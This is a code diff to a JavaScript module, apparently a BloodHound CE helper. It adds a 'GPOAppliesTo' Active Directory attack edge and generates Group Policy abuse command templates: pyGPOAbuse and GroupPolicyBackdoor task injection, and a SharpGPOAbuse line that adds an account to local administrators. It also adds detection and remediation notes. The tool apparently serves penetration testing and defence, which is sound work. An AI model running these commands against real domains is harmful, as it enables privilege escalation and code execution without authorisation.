@@ -69,7 +69,7 @@ function quoteNames(text) {
 // where SpecterOps keeps the up-to-date Linux and Windows abuse commands. Every slug below was
 // verified against the live sitemap. Kinds with no dedicated BH CE page (BadSuccessor, ESC2,
 // UnconstrainedDelegation, PasswordInFile, ReadBitLockerRecovery, HasShadowPrincipal,
-// SelfGrantDelegation, CreateChild, WriteProperty) are intentionally absent and fall back to the
+// SelfGrantDelegation, CreateChild, WriteProperty, GPOAppliesTo) are intentionally absent and fall back to the
 // edges overview page.
 export const BH_EDGE_SLUGS = {
   AbuseTGTDelegation: "abuse-tgt-delegation", AddKeyCredentialLink: "add-key-credential-link",
@@ -306,21 +306,22 @@ function lapsWindows({ tgtName }) {
 const gpb = ({ srcSam, dom, dc }, cmd) =>
   `python3 gpb.py ${cmd} -d ${dom}${dc === "<dc_ip>" ? "" : ` --dc ${dc}`} -u '${srcSam}' -p '<pass>'`;
 const GPB_TASK = "modules_templates/ImmediateTask_create.ini";
-function gpoLinux(ctx, name) {
-  const pyg = `pygpoabuse.py ${as(ctx)} -gpo-id '<gpo_guid>'`;
-  return `# Push an immediate scheduled task to every computer the GPO applies to\n` +
+// With forUser the task goes in the user half of the GPO, where it runs as that user.
+function gpoLinux(ctx, name, forUser = false) {
+  const pyg = `pygpoabuse.py ${as(ctx)} -gpo-id '<gpo_guid>'${forUser ? " -user" : ""}`;
+  return `# Push an immediate scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to\n` +
     `${pyg} -powershell\n` +
     `# Cleanup after pyGPOAbuse, once the task has run\n` +
     `${pyg} --cleanup\n` +
-    `# Or with GroupPolicyBackdoor: set program, arguments and a filter for one computer in the .ini file first\n` +
+    `# Or with GroupPolicyBackdoor: set ${forUser ? "type = user, program and arguments" : "program, arguments and a filter for one computer"} in the .ini file first\n` +
     `${gpb(ctx, "gpo inject")} -n '${name}' -m ${GPB_TASK}\n` +
     `# Cleanup after GroupPolicyBackdoor, with the state folder it printed\n` +
     `${gpb(ctx, "gpo clean")} -sf '<state_folder>'`;
 }
-function gpoWindows({ srcSam }, name) {
-  return `# Push a scheduled task to every computer the GPO applies to (it stays in the GPO until you delete it there)\n` +
-    `SharpGPOAbuse.exe --AddComputerTask --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${name}"\n` +
-    `# Or edit the GPO by hand in the Group Policy console: Computer Configuration, Preferences, Scheduled Tasks\n` +
+function gpoWindows({ srcSam }, name, forUser = false) {
+  return `# Push a scheduled task to every ${forUser ? "user" : "computer"} the GPO applies to (it stays in the GPO until you delete it there)\n` +
+    `SharpGPOAbuse.exe --Add${forUser ? "User" : "Computer"}Task --TaskName Update --Author NT\\SYSTEM --Command cmd.exe --Arguments "/c net localgroup administrators ${srcSam} /add" --GPOName "${name}"\n` +
+    `# Or edit the GPO by hand in the Group Policy console: ${forUser ? "User" : "Computer"} Configuration, Preferences, Scheduled Tasks\n` +
     `gpmc.msc`;
 }
 
@@ -1405,6 +1406,17 @@ export const EDGE_INTEL = {
     opsec: "Modifies SYSVOL GPT.ini & AD gPCFunctionalityVersion (Event ID 5136) followed by Group Policy execution on endpoints.",
     remediation: "Restrict GPO edit permissions strictly to Tier-0 administrators and enforce Protected OUs.",
     references: ["BloodHound CE Edge: GPLink", "MITRE ATT&CK T1484.001"]
+  },
+
+  GPOAppliesTo: {
+    category: "Group Policy",
+    mitre: "T1484.001 (Group Policy Modification)",
+    summary: "The GPO applies to this protected account or computer. AdminSDHolder keeps OU permissions away from it, but not Group Policy, so anyone who can edit the GPO can run code as this user, or as SYSTEM on this computer.",
+    linuxAbuse: (ctx) => gpoLinux(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>", ctx.tgtKind === "User"),
+    windowsAbuse: (ctx) => gpoWindows(ctx, ctx.srcKind === "GPO" ? stripDomain(ctx.srcName) : "<GPO name>", ctx.tgtKind === "User"),
+    opsec: "Changes the GPO in SYSVOL and its version in AD (Event ID 5136), followed by Group Policy execution on the endpoint.",
+    remediation: "Let only Tier-0 administrators edit this GPO, or keep protected accounts in an OU whose GPOs only they can edit.",
+    references: ["MITRE ATT&CK T1484.001"]
   },
 
   WriteGPLink: {
